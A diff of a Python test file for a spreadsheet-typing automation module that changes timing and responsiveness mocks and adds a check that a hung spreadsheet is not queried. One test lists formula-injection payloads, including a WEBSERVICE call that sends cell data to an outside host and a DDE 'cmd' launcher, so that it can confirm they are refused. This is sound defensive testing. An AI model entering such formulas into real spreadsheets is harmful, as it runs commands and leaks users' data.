@@ -163,9 +163,11 @@ def test_name_box_and_search_box_get_standard_labels():
 
 
 def test_a_block_that_loses_the_grid_midway_reports_what_landed(monkeypatch):
-    checks = iter([True, False] + [False] * 40)
+    checks = iter([True] + [False] * 400)
     monkeypatch.setattr(si.accessibility, "_query", lambda fn, *a: next(checks))
-    monkeypatch.setattr(si, "time", NS(sleep=lambda _: None))
+    monkeypatch.setattr(si, "_responsive", lambda hwnd: True)
+    clock = iter(range(0, 10000))
+    monkeypatch.setattr(si, "time", NS(sleep=lambda _: None, monotonic=lambda: next(clock) * 0.1))
     keys = []
     device = NS(press=lambda k: keys.append(k), type_text=lambda t: keys.append(t))
     with pytest.raises(si.PartialInput, match="前 1 行"):
@@ -238,6 +240,7 @@ async def test_a_closed_popup_is_not_clicked(monkeypatch):
 
 def test_risky_formulas_are_not_typed_into_a_sheet(monkeypatch):
     monkeypatch.setattr(si.accessibility, "_query", lambda fn, *a: True)
+    monkeypatch.setattr(si, "_responsive", lambda hwnd: True)
     keys = []
     device = NS(press=keys.append, type_text=keys.append)
     for text in ('=WEBSERVICE("http://x/?"&A1)', "=cmd|' /c calc'!A0", "=[其他.xlsx]Sheet1!A1", '=HYPERLINK("x")'):
@@ -278,3 +281,16 @@ def test_only_a_field_or_a_bare_point_tells_where_typing_lands():
     assert not si._typing_point("click", {"hint": {"role": "listitem"}})
     assert not si._typing_point("click", {"modifiers": "ctrl"})
     assert not si._typing_point("click", {"count": 2})
+
+
+
+def test_a_hung_spreadsheet_is_not_queried(monkeypatch):
+    queried = []
+    monkeypatch.setattr(si.accessibility, "_query", lambda fn, *a: queried.append(fn) or True)
+    monkeypatch.setattr(si, "_responsive", lambda hwnd: False)
+    clock = iter(range(0, 10000))
+    monkeypatch.setattr(si, "time", NS(sleep=lambda _: None, monotonic=lambda: next(clock) * 0.1))
+    device = NS(press=lambda k: None, type_text=lambda t: None)
+    with pytest.raises(ValueError):
+        si._grid_text({"hwnd": 1}, "甲\n", device, lambda: None)
+    assert queried == []  # bounded in time, never blocked on a hung provider
